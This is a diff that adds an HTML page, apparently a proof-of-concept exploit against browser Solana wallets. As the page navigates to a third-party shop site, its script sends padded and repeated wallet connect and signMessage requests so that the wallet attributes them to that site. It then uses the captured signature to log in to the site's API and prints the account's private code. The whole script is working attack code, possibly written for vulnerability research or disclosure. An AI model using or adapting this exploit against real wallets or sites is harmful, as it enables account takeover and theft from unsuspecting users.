@@ -1,0 +1,42 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex,nofollow"><title>Page A</title><style>body{font:18px system-ui;padding:12px;color:#111;background:#fdecec}button{font-size:19px;padding:14px;width:100%;margin:8px 0}pre{white-space:pre-wrap;word-break:break-all;border:2px solid #333;padding:8px;background:#fff}</style></head><body>
+<h2>Page A, second tab</h2><p id="h"></p><pre id="o"></pre>
+<script>
+const V = 'https://syarif07.my.id/spoofing/shop/', q = new URLSearchParams(location.search), o = document.getElementById('o'), t0 = Date.now(), pad = 'x'.repeat(12 * 1048576);
+const tell = x => { if (opener) opener.postMessage(x, location.origin); };
+const log = s => { s = ((Date.now() - t0) / 1000).toFixed(1) + 's  ' + s; o.textContent += s + '\n'; tell({ log: s }); };
+const api = (p, b) => fetch(V + 'api.php?' + p, b ? { method: 'POST', body: JSON.stringify(b) } : {}).then(r => r.json());
+document.getElementById('h').textContent = location.host;
+let step = 1, tries = 0, armed = false, res = null, address = '', text = '';
+const no = () => {}, keep = p => { p.then(v => { res = { v }; }, e => { res = { e }; }); };
+// Sent while the tab leaves for V: a large message, then the wallet requests.
+const send = () => {
+  window.solana.request({ method: 'x', p: pad }).then(no, no);
+  if (step === 1) { keep(window.solana.connect()); return; }
+  window.solana.connect().then(no, no);
+  for (let i = 0; i < 100; i++) window.solana.signMessage([255]).then(no, no);
+  keep(window.solana.signMessage(Array.from(new TextEncoder().encode(text))));
+};
+const end = s => { log(s); tell({ done: 1 }); };
+const leave = async () => {
+  if (step === 2) { text = (await api('do=text&address=' + address)).text; log('A has the login text of ' + new URL(V).host); }
+  if (q.has('stay')) { res = null; send(); log('same requests sent, tab stays'); setTimeout(() => end(!res ? 'no answer' : res.e ? 'refused: ' + JSON.stringify(res.e) : 'answered'), 4000); return; }
+  res = null; armed = true; tries++; tell({ next: step === 1 ? 6000 : 25000 }); setTimeout(() => { location.href = V; }, 600);
+};
+const check = async () => {
+  if (!res || res.e) { log('step ' + step + ' try ' + tries + ': ' + (res ? 'refused ' + JSON.stringify(res.e) : 'no answer')); if (tries < 4) leave(); else end('stopped'); return; }
+  if (step === 1) { address = res.v.publicKey.toString(); log('A has the address ' + address); step = 2; tries = 0; leave(); return; }
+  const r = await api('do=login', { address, text, signature: btoa(String.fromCharCode(...res.v.signature)) });
+  if (!r.token) { end('login refused: ' + JSON.stringify(r)); return; }
+  const me = await api('do=me&token=' + r.token);
+  end('A IS SIGNED IN at ' + new URL(V).host + ' as ' + me.address + '\nPrivate code of this account: ' + me.code);
+};
+addEventListener('pagehide', () => { if (armed) { armed = false; send(); } });
+addEventListener('pageshow', async e => {
+  if (e.persisted) { setTimeout(check, 700); return; }
+  if (!window.solana) { log('no wallet'); return; }
+  let own = 'no'; try { await window.solana.connect({ onlyIfTrusted: true }); own = 'yes'; } catch (x) {}
+  log('own permission: ' + own);
+  if (q.has('stay')) { step = 2; address = q.get('address') || '11111111111111111111111111111111'; }
+  leave();
+});
+</script></body></html>
